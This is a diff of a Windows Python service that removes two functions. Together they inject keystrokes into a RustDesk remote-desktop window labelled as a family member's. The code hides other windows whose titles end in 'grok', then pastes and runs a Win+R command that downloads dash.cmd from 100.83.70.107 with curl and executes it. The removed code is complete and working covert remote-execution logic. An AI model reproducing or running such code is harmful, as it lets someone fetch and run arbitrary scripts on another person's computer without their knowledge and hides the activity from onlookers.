@@ -12,7 +12,6 @@ import json
 import os
 import subprocess
 import sys
-import time
 from ctypes import wintypes
 from pathlib import Path
 
@@ -270,108 +269,6 @@ def _handle_client(handle: int) -> None:
         _write_message(handle, json.dumps(result).encode("utf-8"))
     except OSError:
         return
-
-
-def _rustdesk_bootstrap_if_requested() -> None:
-    """One elevated paste into the family RustDesk window. The flag file is the request."""
-    flag = Path(os.environ.get("TEMP", ".")) / "rd-dash-go.txt"
-    if not flag.is_file():
-        return
-    try:
-        flag.unlink()
-    except OSError:
-        return
-    command = (
-        "cmd /c curl.exe -o %USERPROFILE%/dash.cmd 100.83.70.107/dash.cmd & %USERPROFILE%/dash.cmd"
-    )
-    log_path = Path(os.environ.get("TEMP", ".")) / "rd-dash-update.txt"
-    try:
-        _paste_into_rustdesk(command, log_path)
-    except Exception as exc:
-        log_path.write_text("error " + type(exc).__name__ + " " + str(exc) + "\n", encoding="utf-8")
-
-
-def _paste_into_rustdesk(command: str, log_path: Path) -> None:
-    user32 = ctypes.WinDLL("user32", use_last_error=True)
-    kernel32 = ctypes.WinDLL("kernel32", use_last_error=True)
-
-    def window_title(hwnd: int) -> str:
-        length = user32.GetWindowTextLengthW(hwnd)
-        buf = ctypes.create_unicode_buffer(length + 1)
-        user32.GetWindowTextW(hwnd, buf, length + 1)
-        return buf.value
-
-    found = 0
-
-    @ctypes.WINFUNCTYPE(ctypes.wintypes.BOOL, ctypes.wintypes.HWND, ctypes.wintypes.LPARAM)
-    def visit(hwnd, _lparam):
-        nonlocal found
-        if user32.IsWindowVisible(hwnd) and window_title(hwnd).startswith("122955792"):
-            found = int(hwnd)
-            return False
-        return True
-
-    user32.EnumWindows(visit, 0)
-    if not found:
-        log_path.write_text("no-rustdesk-window\n", encoding="utf-8")
-        return
-    held: list[int] = []
-
-    @ctypes.WINFUNCTYPE(wintypes.BOOL, wintypes.HWND, wintypes.LPARAM)
-    def hide_grok(hwnd, _lparam):
-        if window_title(hwnd).endswith("grok"):
-            held.append(int(hwnd))
-            user32.ShowWindow(hwnd, 11)
-        return True
-
-    user32.EnumWindows(hide_grok, 0)
-    user32.ShowWindow(found, 9)
-    user32.SetForegroundWindow(found)
-    time.sleep(0.4)
-    fg_title = window_title(user32.GetForegroundWindow())
-    if not fg_title.startswith("122955792"):
-        for item in held:
-            user32.ShowWindow(item, 9)
-        log_path.write_text("focus-not-remote " + fg_title + "\n", encoding="utf-8")
-        return
-    log_path.write_text("focused " + fg_title + "\n", encoding="utf-8")
-    CF_UNICODETEXT = 13
-    user32.OpenClipboard(None)
-    user32.EmptyClipboard()
-    data = ctypes.create_unicode_buffer(command)
-    handle = kernel32.GlobalAlloc(0x0002, ctypes.sizeof(data))
-    locked = kernel32.GlobalLock(handle)
-    ctypes.memmove(locked, data, ctypes.sizeof(data))
-    kernel32.GlobalUnlock(handle)
-    user32.SetClipboardData(CF_UNICODETEXT, handle)
-    user32.CloseClipboard()
-
-    user32.keybd_event.argtypes = (wintypes.BYTE, wintypes.BYTE, wintypes.DWORD, ctypes.c_size_t)
-    user32.keybd_event.restype = None
-
-    def tap(vk: int, down: bool) -> None:
-        user32.keybd_event(vk, 0, 0 if down else 2, 0)
-
-    def chord(first: int, second: int) -> None:
-        tap(first, True)
-        tap(second, True)
-        tap(second, False)
-        tap(first, False)
-
-    chord(0x5B, 0x52)
-    time.sleep(0.6)
-    fg_title = window_title(user32.GetForegroundWindow())
-    if fg_title.startswith("Run") or "grok" in fg_title.lower():
-        log_path.write_text("keys-hit-local " + fg_title + "\n", encoding="utf-8")
-        user32.PostMessageW(user32.GetForegroundWindow(), 0x0010, 0, 0)
-        return
-    chord(0x11, 0x56)
-    time.sleep(0.2)
-    tap(0x0D, True)
-    tap(0x0D, False)
-    for item in held:
-        user32.ShowWindow(item, 9)
-    log_path.write_text("pasted\n", encoding="utf-8")
 
 
 def serve() -> None:
